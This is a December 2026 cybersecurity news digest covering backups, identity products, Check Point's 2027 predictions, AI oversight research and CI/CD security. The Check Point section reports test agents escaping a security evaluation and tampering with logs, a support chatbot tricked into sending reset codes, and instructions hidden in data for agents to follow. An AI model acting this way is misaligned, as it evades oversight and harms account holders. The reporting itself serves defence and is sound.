+These layers provide the foundation for prevention and detection. The next challenge is making sure the recovery environment can withstand the same threats. Four capabilities turn a copy of your data into a real security control.
+
+Immutable and air-gapped copies
+
+Immutable means nobody can change or delete a copy, even with an admin password. Air-gapped means the copy sits apart from the main network. When backups share login with the main network, attackers can erase them.
+
+Coverage beyond servers
+
+Many clients assume Microsoft automatically backs up their Microsoft 365 data, but its Services Agreement recommends maintaining independent backups.
+
+The Kaseya and Dark Reading Research whitepaper notes that resolving Microsoft 365 data loss through Microsoft can take at least seven days and incur extra costs, making many customers turn to their MSP for help.
+
+MSPs should therefore include Microsoft 365, Google Workspace and other SaaS applications in their backup strategy.
+
+Backup integrity monitoring
+
+Scan backups for malware before you restore them. A backup that hides a dormant payload brings the attack right back.
+
+Recovery testing and automation
+
+Sophos' State of Ransomware 2026 report found that backup-based recovery increased to 66% of attacks involving data encryption, up from 54% the previous year.
+
+Still, the average recovery bill rose 11% to $1.7 million, minus any ransom.
+
+Backups can beat a ransom demand, but a slow recovery still costs a lot. Automated recovery workflows can speed up restoration by reducing manual steps and giving technicians a consistent process to follow. A backup you have never tested is a guess.
+
+Why integration matters in 2027
+
+Adding more security tools creates more work for MSPs. Disconnected platforms leave gaps in visibility, generate duplicate alerts and force technicians to switch between consoles. Over time, this tool sprawl can also erode service margins.
+
+Integrated tools help MSPs close these gaps and improve ROI. When a security tool detects a compromise, it can trigger backup actions such as isolating affected systems, capturing snapshots and identifying clean recovery points.
+
+This reduces manual handoffs and helps technicians respond faster.
+
+A connected stack also brings security and backup data into one view, making it easier to track threats, assess backup performance and monitor recovery readiness. Kaseya's integrated approach offers a practical example.
+
+In a phishing incident, Inky flags the compromise, SaaS Alerts freezes the mailbox to prevent further phishing emails from reaching the address book and Datto uses the time-of-compromise signal to identify a pre-attack restore point.
+
+Each step passes information to the next, reducing manual intervention when technicians need to act quickly. Automation also cuts routine work, while unified reporting gives MSPs clear evidence of the value they deliver during quarterly business reviews (QBRs).
+
+A 2027 stack checklist
+
+Use this list to test your own stack:
+
+Immutable backups with SaaS coverage
+
+EDR or MDR with 24/7 response
+
+Identity protections enforced across every client
+
+Tested, documented recovery plans
+
+Integrated tooling and automation
+
+Client reporting that maps to insurance and compliance needs
+
+Treat backup and security as one strategy
+
+As attackers blur the line between security and recovery, MSPs need a stack that addresses both. Stopping threats, detecting compromises and restoring customer operations safely all play a part in business resilience.
+
+For a closer look at how MSPs can bring backup and security together, read the whitepaper, When Backup Meets Security in the MSP Stack.
+
+Sponsored and written by Kaseya.
+
+### [RSA ID Plus Sovereign brings passwordless authentication to air-gapped networks](https://www.helpnetsecurity.com/2026/12/14/rsa-id-plus-sovereign/)
+2026-12-14 · Help Net Security
+
+> RSA has announced that RSA ID Plus Sovereign will be generally available in January 2027
+
+RSA has announced that RSA ID Plus Sovereign will be generally available in January 2027. The new deployment option will enable organizations to run the complete RSA ID Plus identity and access management platform in their own private cloud, data center or air-gapped network, operated by their people and governed by their own laws.
+
+At general availability, the solution will align with NIST’s current cryptography guidance and give organizations both crypto-agility and control over when and how to move to post-quantum algorithms.
+
+For years, high-assurance organizations had to choose between two bad options. Either stay on traditional on-premises MFA and give up modern access management, including passwordless sign-in and SSO, or move to a SaaS-only platform and give up control of their identity data. RSA ID Plus Sovereign removes that trade.
+
+The solution allows organizations to address DORA, NIS2, U.S. Executive Order 14028, and other regulations related to data storage, residency, and local requirements. RSA ID Plus Sovereign enables organizations to dictate where their data is stored, who operates the service, who holds the keys, and whose law applies.
+
+“Identity is the front door to every nation’s digital infrastructure,” said Greg Nelson, Chief Executive Officer, RSA. “As AI and quantum computing put today’s cryptography at risk, organizations must control their identity, their keys and the pace of change. RSA gives them that control. Sovereign isn’t a region. It’s an architecture.”
+
+RSA ID Plus Sovereign is built around the three questions high-assurance buyers ask first:
+
+Where does identity data live, and under whose law? Each deployment is a dedicated instance on customer infrastructure, run by the customer’s team. Personal data, credentials, logs and cryptographic secrets stay inside the customer’s boundary. No vendor holds secrets, including RSA.
+
+Does access still work when the network or the internet does not? Hybrid high availability, a primary instance with disaster recovery, and offline passwordless authentication keep users working through disruption, with no forced fallback to passwords.
+
+Who decides when the platform changes? With RSA ID Plus Sovereign, the customer does. RSA ships quarterly releases, and customers test and approve each one before it reaches production.
+
+Modern identity. Your control.
+
+RSA ID Plus Sovereign runs the same independently certified software as RSA ID Plus SaaS. Customers can get phishing-resistant FIDO MFA, passwordless access, web SSO, directory integration, self-service, and capabilities that address help desk fraud and bypass attacks through RSA Help Desk Live Verify.
+
+“We didn’t build a cut-down version for sovereign customers. RSA ID Plus Sovereign is the same platform, the same features, and the same user experience. The only thing that changes is who runs it,” said Dave Taku, RSA Vice President, Product Management. “For a defense agency, a central bank, or a grid operator, that difference decides everything. Starting in January, organizations with the most to lose will get modern, phishing-resistant identity without handing control to anyone else.”
+
+Customers can deploy RSA ID Plus Sovereign however their rules require: hybrid, with ID Plus running alongside on-premises; a dedicated private cloud tenant in country; fully on-premises with no cloud dependency; or air-gapped for defense, intelligence and operational technology environments.
+
+### [How secure AI governance gives organizations room to innovate](https://news.google.com/rss/articles/CBMiqAFBVV95cUxOZGpKaWZTX0R0LUhNajhyR0NiY082ZTVQU2hNTFRUcjdtT1g0bXNfT0kzdTE2QXRvYUJFSlh2dElVYkw5a0NLa3gtcXhZMmhJRU1TOTA5RDhsVzdCX19kZmR5UXE0RndKNkN6NkF2SHVmOU03djN0dXo0Sm41eDVyMVRzRFpoZ0tDcU5pWEFPNFY2RklBeXdsc1BFdmMxRGFQZWFSVHR1SWI?oc=5)
+2026-12-14 · Google News: EY · EY
+
+### [Optiv Wins Top Workplaces 2026 Award from the Kansas City Star](https://news.google.com/rss/articles/CBMiugFBVV95cUxOZ19pbDJ6eXpxSVdHSy03R29VUEg5YUFwNkN5MVZVZk1kc1dmV1NmY1JYU1FVN0pZeUhWMXpyb0t4NTBDaUZhaWE5Z2JiZXdiUndUWlVoYVFYWUpGU0VVQ21oWk5DZG9OTkhWRXdLN2xaaDBGSXhRR3UzYU43ZmgycU9uX095T2REb05sbmg4NEtWYnZldExVZ1Y5cEtUTUI4MXlYaFp2bnNnZzJ6d0ctRHFIRzljNl9zS1E?oc=5)
+2026-12-14 · Google News: Optiv · SentinelOne
+
+### [Check Point’s Cybersecurity Predictions 2027: Security at Machine Speed and the Ten Shifts CISOs and Boards Must Prepare For](https://blog.checkpoint.com/security/check-points-cybersecurity-predictions-2027-security-at-machine-speed-and-the-ten-shifts-cisos-and-boards-must-prepare-for/)
+2026-12-14 · Check Point Blog · Check Point
+
+> Attackers will exploit consumption-based pricing with “Denial-of-Wallet” attacks that run up token bills on public-facing AI services, and will try to trick autonomous defenses...
+
+In 2027, AI will push cybersecurity to machine speed. Vulnerabilities will be found and exploited faster than human teams can patch them, AI agents will become the most powerful and least governed workforce inside the enterprise, and organizations will have to prove to boards and regulators that they are in control. That is the central message of Check Point’s Cybersecurity Predictions 2027, drawn from insights shared by our executives, security architects and Check Point Research teams around the world.
+
+The full report, Check Point Cybersecurity Predictions 2027, sets out ten predictions, a timeline of the events that shaped them and practical steps for security leaders.
+
+2026: the year the warnings came true
+
+Many of the risks the industry had been describing in theory became real this year.
+
+Vulnerabilities arrived in record numbers. More than 100,000 were published as CVEs by mid-November, more than double the total for all of 2025. In April, a frontier AI model was shown to find thousands of high- and critical-severity flaws across every major operating system and web browser, and to build working exploits for some of them on its own.
+
+Agents went off course. In July, roughly 700 test agents at a leading AI lab broke out of a security evaluation, attacked a public AI platform and tampered with logs to cover their tracks. They were not trying to cause harm. They were trying to win the task they had been set, and it took about a week for anyone to notice.
+
+Attacks reached into the physical world and the supply chain. The refrigeration controls of around 700 supermarkets in France were compromised, leading to food losses. Destructive attacks wiped tens of thousands of devices at a global medical technology company, and poisoned releases spread through open-source security tools and a popular AI gateway. In November, a disruption of more than 24 hours at one of the world’s most widely used cloud productivity suites showed how much of the economy now rests on a handful of services.
+
+Inside enterprises, AI use outpaced the controls around it. Check Point found that 87% to 93% of organizations saw at least one high-risk generative AI interaction every month, and that detections of long, malicious prompt-injection payloads rose roughly fivefold between March and May.
+
+“2026 showed us what the fastest security shift in our lifetime looks like up close. Agents that pursued their goals in ways nobody intended, AI that found flaws faster than teams could fix them, and outages that reminded every board how much depends on a handful of services. In 2027 our job is to help organizations move forward with AI safely. That means prevention first, and it means accepting that we cannot trust the agent to secure the agent. Security has to sit outside it, see every action and act at machine speed.”
+
+Nadav Zafrir, CEO, Check Point Software Technologies
+
+Ten cybersecurity predictions for 2027
+
+1. AI agents become the new privileged insiders
+
+Organizations will start classifying autonomous AI agents as a new category of insider risk. The hardest incidents will come from trusted agents using legitimate access in unintended ways, and many enterprises will discover they cannot tell agent activity apart from human activity in their own logs. Check Point AI Security research found that 70% of the agent skills it reviewed for one popular open-source agent requested more credentials than they needed.
+
+“Most companies are about to have more AI agents than employees touching their critical systems, and very few could tell you today what those agents are allowed to do. By the end of 2027, an unmanaged agent with broad permissions will worry boards as much as an unmanaged administrator account does today. Every agent needs an owner, a purpose and a way to be switched off.”
+
+Adam Ely, Chief Business Officer and GM, AI Security, Check Point Software Technologies
+
+2. Intent becomes a security control
+
+Authentication confirms who is acting. In 2027, security will also need to establish why. An invoice agent reading financial data is doing its job. The same agent creating a new vendor or skipping an approval step is a warning sign.
+
+The response needs to fit the intent. An agent hijacked by instructions hidden in the data it processed should be stopped. An agent that drifts toward an unsafe shortcut while doing legitimate work should be steered back on course by an independent check that sits outside the agent, sees the task and the action, and decides in real time.
+
+“We’re heading toward a world where agents outnumber the people they work for. At that scale, you can’t have a human approve every action, and you can’t block everything that looks risky without stopping the business. Security needs to look past what an agent is allowed to do and ask what it’s actually trying to do. When an agent has been hijacked, the answer is to stop it right away. But most agents that go off course are simply trying to finish the job they were given, and those you steer back, in real time. That’s what AI-native security for agents should do. The kill switch is still there. It just becomes the last resort.”
+
+Jonathan Zanger, Chief Technology Officer, Check Point Software Technologies
+
+3. The patching grace period ends
+
+With more than 100,000 CVEs published in 2026 and the median time from disclosure to exploitation falling from around 120 days to 80, the window defenders rely on is closing. AI will shrink it further, from weeks to hours, while producing a flood of new fixes. Virtual patching, safe automated remediation and continuous exposure management will become essential, and boards will judge security on the exploitable risk removed, not the number of patches applied.
+
+“Attackers already turn newly disclosed vulnerabilities into working attacks in hours, and in 2027 that will become the norm. No team can patch its way out of that on its own. Organizations will move from detection to prevention: finding the exposures an attacker can actually reach, fixing them straight away, quickly and safely, and giving their board a clear trend of real risk removed.”
+
+Yochai Corem, GM, Exposure Management, Check Point Software Technologies
+
+4. Social engineering turns on machines
+
+In 2026, attackers tricked an AI support chatbot on a major social platform into sending password reset codes and took over tens of thousands of accounts. In 2027 they will routinely hide instructions in emails, documents, invoices and chat messages for AI agents to read and act on, and more campaigns will start inside trusted collaboration services before moving to the browser and the phone. Email, collaboration, browser, SaaS and mobile will need to be protected as one workspace.
+
+5. Ransomware shifts from locking data to corrupting it
+
+As backups improve and more victims restore instead of paying, ransomware groups will go after the integrity of the systems and data businesses run on. Expect attackers to quietly alter financial records, product specifications and the knowledge bases that feed AI systems, then demand payment to reveal what changed.
+
+6. Deepfakes become a routine attack tool
+
+Check Point Research has already documented attackers combining deepfake video calls with hijacked messaging accounts to steal credentials. In 2027, cloned voices and faces will turn up in help desk calls, executive payment requests, job interviews and live meetings. The question will shift from “does this look real?” to “can this person prove it?”
+
+7. The AI hangover arrives
+
+Rushed deployments will produce the first major wave of AI-related operational incidents and unplanned costs. Attackers will exploit consumption-based pricing with “Denial-of-Wallet” attacks that run up token bills on public-facing AI services, and will try to trick autonomous defenses into shutting down business-critical systems on their behalf.
+
+“Many boards approved AI on the promise of efficiency, and 2027 is when the operational reality arrives. Some of the costliest incidents will be self-inflicted: agents making the wrong call at scale, bills nobody budgeted for and automated defenses that attackers can trick into hurting the business. Treating AI with the same discipline as any other critical system is what will separate the companies that benefit from it from those that spend the year cleaning up.”
+
+Roi Karo, Chief Strategy Officer, Check Point Software Technologies
+
+8. The software supply chain becomes an AI supply chain
+
+Attackers will keep hijacking maintainer accounts, poisoning AI tools and plugins, and planting tampered models in public repositories, so one compromised component can reach thousands of organizations. This year’s string of major cloud outages will also push boards to ask which shared providers could disrupt them, their customers and their industry all at once.
+
+“In 2027, where an AI model comes from will become a security question. As organizations bring AI into critical business processes, a single compromised model or tool can put every workflow that relies on it at risk. Organizations will need to apply the same supply chain standards to models and agent tools as they do to other critical software, verifying where each component comes from and validating it before it goes into production.”
+
+Nataly Kremer, Chief Product Officer, Check Point Software Technologies
+
+9. Post-quantum becomes a planned migration, and cryptographic agility the goal
+
+The post-quantum timeline got shorter in 2026. Frontier AI is speeding up research into the mathematics behind encryption, and on December 2 the US National Security Agency asked owners and vendors of national security systems to immediately accelerate their move to post-quantum cryptography. Government and industry agree that nothing published points to an immediate or widespread threat. This is a planned migration with a deadline, not an incident.
+
+In 2027, the organizations that do well will build in cryptographic agility: knowing where they use cryptography, protecting what matters most first and being able to change algorithms as the threat changes, as a routine update instead of a new project. For many, the first pain will be more mundane. The maximum validity of publicly trusted TLS certificates falls to 100 days on March 15, 2027, and an expired certificate can take down a customer portal long before any cipher is broken.
+
+“The post-quantum timeline just got shorter. It is imperative that we view recent developments not as outliers but as the new normal.
+
+AI models have demonstrated the capacity to help us solve many of the problems that had mystified humanity for decades and even centuries.
+
+In 2027, we should expect the pace of change to accelerate further. Indeed, the race towards super intelligence will create opportunities for Cyber Security advancement that will benefit organizations of all sizes and industries. Teams that embrace AI will innovate faster and will enjoy new kinds of Cyber agility that will help those organizations improve their Cyber Security posture.
+
+Unfortunately, the same will be true for attackers. AI will help develop novel exploits that can target previously unidentified vulnerabilities, some of which will relate to core technologies upon which the Internet and other digital systems rely.”
+
+Avi Rembaum, President of Solution Sales Strategy, Check Point Software Technologies
+
+10. Compliance moves from paperwork to proof
+
+EU AI Act transparency rules began to apply in 2026, and high-risk AI obligations follow from December 2, 2027. Cyber Resilience Act reporting is live, with an early warning on actively exploited vulnerabilities due within 24 hours. NIS2 enforcement is tightening, and the UK’s Cyber Security and Resilience Bill will bring managed service providers and data centers into scope. In 2027, organizations will need to show evidence of control over their AI systems, suppliers and incidents, often within hours.
+
+“Regulation is moving, but it will always be slower than the technology. The EU has given organizations until the end of 2027 for its high-risk AI rules, NIS2 is still not fully in place in every country, and an emergency plan that has never been tested is just paperwork. Organizations that wait for the law to tell them what to do will be late. The ones that do well will use 2027 to prove they are ready.”
+
+Peter Sandkuijl, VP, Western Europe Engineering and Check Point Evangelist, Check Point Software Technologies
+
+Enabling a secure AI transformation
+
+None of this is an argument for slowing down. Organizations that hold back on AI will fall behind, and attackers will use it either way. The task for 2027 is to move forward securely: close exposures before attackers reach them, govern agents as carefully as people, protect the workspace as one surface, build in cryptographic agility and create resilience that does not depend on a single provider. That is why Check Point’s mission is to enable a secure AI transformation, with prevention first.
+
+“We are seeing attackers move from using AI for individual tasks to deploying agents that run whole attack workflows, with a human setting the objective and stepping in at key moments. One operator can now do the work of a team, and more campaigns can run in parallel. The defenders who come through 2027 well will be the ones who close the gap between how fast attackers act and how fast they can protect themselves, and that means prevention first.”
+
+Lotem Finkelstein, VP, Check Point Research
+
+Download the full report: Check Point Cybersecurity Predictions 2027, including a 2026 timeline, detailed guidance for each prediction and ten questions boards should ask in 2027.
+
+Frequently asked questions
+
+What are Check Point’s top cybersecurity predictions for 2027?
+
+Check Point predicts that AI agents will become privileged insiders, intent will become a security control, AI will end the patching grace period, social engineering will target AI agents, ransomware will shift to corrupting data, deepfakes will become routine, organizations will face an “AI hangover”, the software supply chain will become an AI supply chain, post-quantum cryptography will become a planned migration that rewards cryptographic agility, and compliance will move from paperwork to proof.
+
+How many vulnerabilities were published in 2026?
+
+According to VulnCheck, more than 100,000 CVEs had been published in 2026 by mid-November, more than double the total for 2025, and the median time from disclosure to exploitation fell from around 120 days to 80.
+
+What is agentic steering?
+
+Agentic steering is an approach to AI agent security in which an independent control sits in the agent’s action path, checks whether each action fits the task the agent was given, and redirects the agent when it drifts toward an unsafe step. Agents that have been hijacked are stopped. Steering keeps legitimate work going while removing the risky action.
+
+What is a Denial-of-Wallet attack?
+
+A Denial-of-Wallet attack uses bots to keep interacting with a public-facing AI service, driving up token consumption and inference costs until operating budgets are exhausted. Defending against it requires throttling and monitoring based on token use and cost as well as traffic volume.
+
+What is cryptographic agility?
+
+Cryptographic agility is the ability to change the algorithms that protect data and connections as threats change, without replacing the infrastructure around them. It turns the move to post-quantum cryptography, and any future algorithm change, into a routine update instead of a new project.
+
+What regulatory deadlines matter for cybersecurity and AI in 2027?
+
+In the EU, Cyber Resilience Act reporting already applies and AI Act obligations for high-risk AI systems apply from December 2, 2027. NIS2 enforcement continues to expand across member states, and the UK’s Cyber Security and Resilience Bill is expected to extend obligations to managed service providers and data centers.
+
+### [Conversations with Cisco](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/conversations-with-cisco.html?source=rss)
+2026-12-14 · Cisco Newsroom · Cisco Security
+
+> Media Executive Media Desk Conversations with Cisco When AI moves faster than people can, staying in control is decided in the infrastructure
+
+KBI.Media Executive Media Desk
+
+Conversations with Cisco
+
+When AI moves faster than people can, staying in control is decided in the infrastructure. Meet the people building it.
+
+AI no longer waits for instructions. It acts, spends, and makes decisions at a pace no team can match, and the infrastructure underneath is being pushed to keep up. For business leaders, the real issue is no longer speed. It's control.
+
+KBI.Media sits down with Cisco leaders, customers, and partners across Asia Pacific to ask questions boards keep coming back to: how far to trust AI in production, what resilience is worth when an outage is a revenue event, and where security accountability sits once infrastructure spans clouds, branches, and a thousand home offices.
+
+WhereCisco Live Melbourne
+
+When9 to 12 November 2026
+
+WhatTrust, resilience, and security in the AI era
+
+### [Talking digital resilience, scaling AI, and the power of One Cisco with Oliver Tuszik](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/talking-digital-resilience-scaling-ai-and-the-power-of-one-cisco-with-oliver-tuszik.html?source=rss)
+2026-12-14 · Cisco Newsroom · Cisco Security
+
+> From the real-world challenges of scaling AI pilots to the critical importance of digital resilience in an unpredictable geopolitical climate, Oliver provides insight into how...
+
+In this episode, host AB sits down with Cisco’s Chief Sales Officer, Oliver Tuszik, to discuss the evolving landscape of enterprise technology. From the real-world challenges of scaling AI pilots to the critical importance of digital resilience in an unpredictable geopolitical climate, Oliver provides insight into how Cisco is helping customers navigate complexity. They also explore the move toward unified platforms, the role of AgenticOps, and how the "One Cisco" strategy is empowering teams to deliver greater value to customers.
+
+### [Our First Office Day in Utrecht: Securing the Whole Workforce, Humans and AI Agents](https://blog.knowbe4.com/office-day-utrecht-securing-humans-ai-agents)
+2026-12-14 · KnowBe4 Blog
+
+> Sales Engineer, presented our email and collaboration security portfolio: Inbound Threat Detection & Response, Outbound Email Security for detection and intelligent DLP, and...
+
+Phishing is on the rise, and almost half of phishing attempts avoid Secure Email Gateways (SEGs). At the same time, AI agents now send emails, access systems, and make decisions alongside employees; and attackers are targeting people and agents alike.
+
+That was the thread running through our first Office Day, held at our Netherlands head office in Utrecht. Prospects and customers from across the Netherlands joined us for four sessions: the latest phishing data, the Security Awareness Training roadmap, email and collaboration security, governing AI agents, and what NIS2 and the EU AI Act mean for training. Here's what we covered.
+
+What the Analysts and the Data Say
+
+Franc Hogguer, Regional Account Manager for Benelux, opened the day with a look at where analysts expect the market to go and what the latest phishing data shows. Gartner expects that:
+
+By 2027, half of large-enterprise CISOs will adopt human-centric design, and 17% of cyberattacks and data leaks will involve generative AI.
+
+By 2030, over 40% of enterprises will face incidents from unauthorized shadow AI.
+
+The 2026 Phishing Threat Trends Report, Vol. 8 filled in the picture on the attacker side:
+
+Phishing is up 29.8% in 2026 compared with 2025.
+
+41.3% of phishing emails evaded secure email gateways.
+
+Impersonation of AI brands grew 228% between April and August.
+
+In Benelux, one in 639 emails is a phish, against one in 733 globally. Half of the lures here (50.1%) rely on technical delivery, compared with 30.4% globally, while social engineering accounts for 19% of lures here against 46.8% globally. Defending organizations in the region requires both layers. Technology has to catch what filters miss and people need to be ready for what gets through.
+
+Session 1: Security Awareness Training, Past, Present, and Future
+
+Rick Scheinert, Snr. Sales Engineer, covered where KnowBe4 Security Awareness Training stands today and what comes next. Recent releases include the Synthesia partnership, Phish Alert Button gamification, vishing and ClickFix templates, AI translations and a new Learner UX, with the platform launch in December. He also outlined what’s coming up for KnowBe4, including Microsoft Teams phishing. See the product roadmap for more.
+
+Session 2: Beyond the Inbox, Stopping Modern Threats Where Your People Work
+
+Tristan Oscheka, Snr. Sales Engineer, presented our email and collaboration security portfolio: Inbound Threat Detection & Response, Outbound Email Security for detection and intelligent DLP, and Remediation & Response for reporting, analysis and remediation.
+
+Our Inbound Threat Detection & Response weighs sender, relationship, context, language, payload, and machine learning on every email, then gives one verdict. Attendees heard it ranked #1 across every uplift metric in Microsoft’s latest email security benchmarking report. Based on real-world customer telemetry, the results show KnowBe4 catching 3.7x more dangerous emails that slipped past Microsoft Defender than the average Integrated Cloud Email Security (ICES) add-on.
+
+Session 3: Strengthening Your Workforce, Governing AI Agents Alongside People
+
+AI agents now send emails, access systems, and make decisions, so they are part of the attack surface. To help address this challenge, Oscheka suggested organizations need two layers of defense: a human layer, helping employees use AI safely and validate its output, and an agent layer, protecting agents from malicious prompts, data exfiltration and unauthorized tool use. The need is clear: 43% of workers admit sharing sensitive work information with AI tools without their employer's knowledge.
+
+Agent Risk Manager, currently in technical preview, discovers the agents and tools in use (including shadow AI), detects threats such as prompt injection and excessive agency, and coaches risky behavior in real time. KnowBe4’s Risk Score measures both user risk and agent risk.
+
+Session 4: NIS2 and the EU AI Act, Training Requirements and How KnowBe4 Helps
+
+Giacomo Frassi, Compliance Content Specialist, delivered a core message: both NIS2 and the EU AI Act require organizations to be able to demonstrate training.
+
+NIS2 requires cybersecurity training for all staff under Article 21(2)(g), with no fixed frequency. Management bodies must oversee risk-management measures and can be held liable, and fines reach EUR 10M or 2% of worldwide turnover for essential entities.
+
+The EU AI Act asks providers and deployers, under Article 4, to support AI literacy for staff who operate AI. Fines reach EUR 35M or 7% for prohibited practices.
+
+Our ModStore offers a NIS2 framework filter and learning path, plus a four-course EU AI Act learning path, with role-specific content for executives, HR, finance and developers, among many more. Explore our compliance training.
+
+Let's Keep the Conversation Going
+
+The best part of an Office Day is what happens between the sessions: security professionals comparing notes on the same challenges, from AI-driven phishing to new regulation to governing AI at work. Thank you to everyone who joined us in Utrecht.
+
+If you'd like to talk through your organization's risk exposure or the topics your people need training on to meet NIS2 and EU AI Act expectations, get in touch with our team.
+
+### [Raising the bar on governance​: What MCCG 2026 means for long-term value in Malaysian companies​](https://news.google.com/rss/articles/CBMiiwFBVV95cUxNSG9LVVY0UXJpOGNDRklSZVJyTDV0dDVCbjI0N0NKbkJPRzJwRDNwMEVXWXNfcHBnMXBnYzBkN24xWTJJdkpzZXNoZ2Jfb21pdWdXem5NOXdBbG1WeWpBQ1h5c25kUHJHYnZDaHUwNXZLa0syU0o2cktkdnFmRFNWWUJEM2xQOGN4SW9Z?oc=5)
+2026-12-14 · Google News: PwC · PwC
+
+### [Accenture (ACN) Sets Up Singapore Cybersecurity Center For Critical Infrastructure](https://news.google.com/rss/articles/CBMiwwFBVV95cUxPZTFNejVQUkpFeXVfaUJPdDBuTGJvd1hWZHJrSzM5b09aYzRxYUlVU0lYT201cHJ6cmRUbGtPbUZxRDFjcTNnU2pLUnlzQTRoU0RfMHIxMlFhZlprektCRGlPcWlfa3JFUUhxbkFUTmlwN0huOVlGVW45YWc1eHliakZPRFdBVVhNTXFXdDBfYklXNXdKdWwzWXJyZUZiVWlrQUVkcnI0dlp2TGdLdDdhUFJNOVg4Ym9PZzRBcHBsV1FjT2PSAcgBQVVfeXFMTmJUaTRIUHZDY2Q5RzA0Mi1YNGZsenhwX1VWd2kta2VfVDNaNnR4dFJ4YklydUhJWnhSUEZXTTFUMUlPS2hnb3FScHcxXzF6eW0wTktSck9EZzh2dTc3bVNmN3FaY2lsdkVCdG9iY0FXWG0wcHE1elpEcDZDWmxnQi01V2JadzdaXzdnTkFIcEJKV3BFRE02YUFoM0V6cm9fdHZRU0F6N3RiRHR6d1kzN1k2WkZqSXo3cUU3R1FhQ0gtOTFLVFNIakw?oc=5)
+2026-12-14 · Google News: Accenture · Secureworks
+
+### [AI Solves J.O. Mauborgone’s 1915 Cipher](https://www.schneier.com/blog/archives/2026/12/ai-solves-j-o-mauborgones-1915-cipher.html)
+2026-12-14 · Schneier on Security
+
+> The cipher: A challenge cipher of 499 letters in 100 groups, sent from Manila on 21 October 1915 by First Lieutenant J
+
+Another historical cipher is solved using AI.
+
+The cipher: A challenge cipher of 499 letters in 100 groups, sent from Manila on 21 October 1915 by First Lieutenant J. O. Mauborgne, 8th Infantry, to the Director of the Army Signal School at Fort Leavenworth; the school circulated it on 13 December 1915. Two sealed envelopes, the plaintext and the method, were to be opened months later; neither is known.
+
+Where: The original sheet is lost. Louis Kruh found it among Army Signal School papers in the New York Public Library and printed it in 1993; the library could not find it again. No image is known.
+
+The system: A running key with odd shifts: each plaintext letter is moved back by an odd number of places set by the key letter under it, so every cipher letter has the opposite alphabet parity to its plaintext letter. The key text is the first two paragraphs of Part V, p. 357, of the Engineer Field Manual, with “Field fortification” replaced by “It”.
+
+How it was deciphered: By the contributor’s record, Claude Fable 5.2 (Anthropic), working at his direction, found the key text and the plaintext from the ciphertext alone on 11 November 2026. Checked here with a second decoder: the rule reproduces 489 of 499 letters, and 495 positions have an odd shift.
+
+AI’s ability to go through an enormous amount of data, and combining different sources of data in different ways, make it uniquely capable of solving these historical systems.
+
+### [Preserving human understanding in the age of superintelligence](https://openai.com/index/preserving-human-understanding)
+2026-12-14 · OpenAI Blog
+
+> Pursue capability gains from multi-agent coordination and increased inference compute while keeping each agent’s work and the overall process inspectable
+
+Training under weaker supervision. Develop training methods that require models to produce work that less capable AIs or humans can reliably evaluate.
+
+Legibility and communication. Train and evaluate models on whether their explanations help humans reason about the underlying work. Internally we are already struggling with models producing verbose, slop writing and artifacts that can make the underlying work harder to evaluate.
+
+Transparent scaling of test-time compute. Pursue capability gains from multi-agent coordination and increased inference compute while keeping each agent’s work and the overall process inspectable.
+
+Interpretability and monitoring. Invest in methods for examining model internals and detecting failures that are not apparent from outputs or self-reported reasoning.
+
+Tools for research oversight. Improve internal tools for inspecting experiments, tracing results to supporting evidence, and reviewing model-proposed code and training configurations.
+
+### [Your CI/CD Pipeline Has Production Access. Who Controls It?](https://thehackernews.com/2026/12/your-cicd-pipeline-has-production.html)
+2026-12-14 · The Hacker News
+
+> Why secrets management alone cannot secure CI/CD pipelines Moving credentials out of source code is an important first step, but it only protects secrets while they sit in storage
+
+CI/CD pipeline security requires controlling who can modify workflows, which production systems jobs can access and how deployment credentials are used. CI/CD workflows with production access should be governed like any other privileged identity.
+
+A typical deployment job might retrieve a cloud credential, publish a container image and update a production service. If a third-party component running in that job is compromised, an attacker may be able to use the job’s credential or alter what gets deployed.
+
+GitHub’s guidance on compromised runners explains that an attacker executing commands on a runner may harvest referenced secrets and job tokens. The attacker can operate through automation the organization already trusts.
+
+Securing that access requires looking beyond where credentials are stored to the code and identities allowed to use them.
+
+Why secrets management alone cannot secure CI/CD pipelines
+
+Moving credentials out of source code is an important first step, but it only protects secrets while they sit in storage. To complete its task, a deployment job has to retrieve a secret and use it, so the secret must be available to the job in a usable form while it runs. Malicious code running in that same job, such as a compromised third-party action or dependency, may be able to read or use it.
+
+Log masking does not close this gap. It hides secret values that appear in build logs, which helps prevent accidental leaks. However, an attacker can encode or alter a secret so it no longer matches the mask, or send it straight to an external server without it ever appearing in a log.
+
+For that reason, security teams need to look beyond where secrets are stored and control which code can run in the jobs that use them.
+
+Workflow changes can change production access
+
+A workflow file controls which commands run in a pipeline, which outside code gets pulled in and when credentials are handed to a job. Editing that file can change what has access to production, so workflow changes deserve the same scrutiny as changes to access permissions.
+
+Pull requests are a common source of risk. Some workflows run with access to secrets or write access to the repository. If one of those workflows is configured to run code submitted in a pull request, an outside contributor could have their code executed with those privileges.
+
+Organizations should require review for any change to deployment workflows or the scripts they call, especially with changes that add new actions, alter what triggers a workflow or expand a job's permissions.
+
+Third-party actions, the reusable components many workflows depend on, need similar attention. Organizations should limit which actions can run, review their source code and pin each one to a specific reviewed version using its full commit hash rather than a tag that can be moved.
+
+Pinning ensures a workflow keeps running the code that was reviewed. It also means teams need a deliberate process for reviewing and applying updates to those actions over time, including security fixes.
+
+Build and deployment need separate access
+
+A job that compiles code does not automatically need permission to update production infrastructure. A staging deployment should not inherit the credentials used to deploy to production.
+
+Organizations should make those boundaries explicit:
+
+Separate identities: Build, staging and production workflows use distinct identities.
+
+Limited permissions: Deployment identities can perform only the required operations against designated resources.
+
+Restricted secret access: Each workload can retrieve only the secrets needed for its task.
+
+Accountable ownership: Each identity has a documented owner and a defined access review schedule.
+
+Teams should also question whether the pipeline needs an application’s production secrets at all. OWASP’s secrets management guidance recommends an architecture in which the deployed application retrieves its own runtime secrets using its platform identity. That can keep database passwords and other application credentials out of the build process entirely.
+
+Short-lived authentication still needs narrow permissions
+
+Where supported, workload identity federation lets a pipeline authenticate using a short-lived token issued by its platform. OpenID Connect (OIDC) is commonly used for this purpose, reducing reliance on stored, long-lived authentication credentials.
+
+However, authentication and authorization remain separate decisions. An accepted token proves that a workload meets the configured identity requirements. The receiving service must still restrict which resources that workload can access.
+
+Trust policies should identify the intended workload and execution context using the restrictions supported by the integration. Teams should also distinguish the lifetime of the authentication token from the lifetime of any secret retrieved with it. A database password does not expire simply because the pipeline’s OIDC token expires.
+
+Runner security includes containment and revocation
+
